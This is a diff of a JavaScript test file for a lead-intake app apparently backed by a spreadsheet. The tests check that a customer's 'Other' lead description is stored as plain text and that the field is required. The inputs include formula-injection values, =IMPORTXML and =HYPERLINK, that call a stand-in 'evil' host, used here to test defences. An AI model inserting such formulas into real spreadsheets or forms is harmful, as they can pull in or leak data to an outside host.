@@ -158,6 +158,18 @@ test('text that looks like a formula is stored as plain text', () => {
   assert.equal(t.leads.raw[1][nameColumn], `'=HYPERLINK("http://evil")`);
 });
 
+test('"Other" is saved with the customer description, as plain text', () => {
+  const t = ready();
+  const draft = t.post({ action: 'create', requirements: { ...REQUIREMENTS, leadType: 'other', leadTypeOther: '=IMPORTXML("http://evil")' } });
+  t.post({ action: 'submit', ref: draft.lead.reference, token: draft.editToken, contact: CONTACT });
+  const col = M.REGISTER_COLUMNS.indexOf('Lead Type');
+  assert.equal(t.leads.raw[1][col], 'Other: =IMPORTXML("http://evil")');
+  assert.match(t.sent.map((m) => m.body || m.text || '').join('\n'), /Requirement: Other – =IMPORTXML/);
+  const missing = t.post({ action: 'create', requirements: { ...REQUIREMENTS, leadType: 'other' } });
+  assert.equal(missing.status, 422);
+  assert.ok(missing.errors.leadTypeOther);
+});
+
 test('staff edits survive: status, notes and quote link are never overwritten', () => {
   const t = ready();
   t.properties.set('SHARED_SECRET', 'shh');
